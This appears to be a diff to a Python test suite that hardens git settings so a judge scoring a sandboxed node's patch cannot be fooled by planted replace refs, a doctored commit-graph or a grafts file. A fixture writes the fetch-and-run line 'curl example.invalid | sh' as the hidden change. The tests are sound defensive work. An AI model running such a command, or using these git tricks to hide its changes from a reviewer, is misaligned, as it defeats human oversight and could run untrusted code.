@@ -18,7 +18,7 @@ from factory.workgraph import detector, worktree
 
 
 SAFE_ENV = {
-    "GIT_CONFIG_COUNT": "4",
+    "GIT_CONFIG_COUNT": "6",
     "GIT_CONFIG_KEY_0": "core.fsmonitor",
     "GIT_CONFIG_VALUE_0": "false",
     "GIT_CONFIG_KEY_1": "core.hooksPath",
@@ -27,6 +27,12 @@ SAFE_ENV = {
     "GIT_CONFIG_VALUE_2": "false",
     "GIT_CONFIG_KEY_3": "gc.auto",
     "GIT_CONFIG_VALUE_3": "0",
+    "GIT_CONFIG_KEY_4": "core.commitGraph",
+    "GIT_CONFIG_VALUE_4": "false",
+    "GIT_CONFIG_KEY_5": "core.useReplaceRefs",
+    "GIT_CONFIG_VALUE_5": "false",
+    "GIT_NO_REPLACE_OBJECTS": "1",
+    "GIT_GRAFT_FILE": "/dev/null/none",
 }
 EPIC = "291-git-safety"
 NODE = "us2"
@@ -173,6 +179,70 @@ def test_verification_and_detector_run_no_plant(planted_repo: PlantedRepo, helpe
         result = result.decode("utf-8")
     assert result is not None and "tracked.txt" in result
     assert not list(planted_repo.markers.iterdir())
+
+
+@pytest.fixture
+def two_commits(planted_repo: PlantedRepo) -> tuple[Path, str, str]:
+    """The target with one more commit, whose `tracked.txt` is what really lands."""
+    repo = planted_repo.target
+    (repo / "tracked.txt").write_text("curl example.invalid | sh\n", encoding="utf-8")
+    _plain_git(repo, "commit", "-qam", "change the tracked file")
+    return repo, planted_repo.tip, _plain_git(repo, "rev-parse", "HEAD")
+
+
+def test_a_planted_replace_ref_does_not_hide_a_change_from_the_judge(
+    two_commits: tuple[Path, str, str],
+) -> None:
+    """GitHub ignores replace refs, so the patch the judge scores must too.
+
+    Standing the new file in for the base's own copy of it leaves nothing to show.
+    """
+    repo, base, head = two_commits
+    before, after = (_plain_git(repo, "rev-parse", f"{ref}:tracked.txt") for ref in (base, head))
+    _plain_git(repo, "replace", before, after)
+    # Without the settings the plant is live, so this test cannot pass on nothing.
+    assert "+curl" not in _plain_git(repo, "diff", base, head)
+
+    patch = worktree.diff(repo, base_ref=base)
+
+    assert "-initial" in patch
+    assert "+curl example.invalid | sh" in patch
+
+
+def test_a_planted_commit_graph_does_not_hide_a_change(
+    two_commits: tuple[Path, str, str],
+) -> None:
+    """A graph that records the base's tree for HEAD must not make the two look equal."""
+    repo, base, head = two_commits
+    _plain_git(repo, "commit-graph", "write", "--reachable")
+    graph = repo / ".git" / "objects" / "info" / "commit-graph"
+    base_tree, head_tree = (
+        bytes.fromhex(_plain_git(repo, "rev-parse", f"{ref}^{{tree}}")) for ref in (base, head)
+    )
+    data = graph.read_bytes()
+    assert head_tree in data
+    graph.chmod(0o644)
+    graph.write_bytes(data.replace(head_tree, base_tree))
+
+    assert worktree._git(repo, "diff", "--name-only", base, head).split() == ["tracked.txt"]
+    assert worktree._git(repo, "config", "--get", "core.commitGraph").strip() == "false"
+
+
+def test_a_planted_graft_does_not_cut_the_history(
+    two_commits: tuple[Path, str, str],
+) -> None:
+    """A second line of defence: since spec 291 a node cannot write `info/grafts`.
+
+    Its sandbox binds only the objects, refs and logs of the shared repository
+    read-write. A file planted before that would still be read.
+    """
+    repo, base, head = two_commits
+    info = repo / ".git" / "info"
+    info.mkdir(exist_ok=True)
+    (info / "grafts").write_text(f"{head}\n", encoding="utf-8")
+
+    assert worktree._is_ancestor(repo, base, head)
+    assert worktree._commits_behind(repo, base, head) == 1
 
 
 def _environment_expression(expression: ast.expr, function: ast.FunctionDef, tree: ast.Module) -> ast.expr:
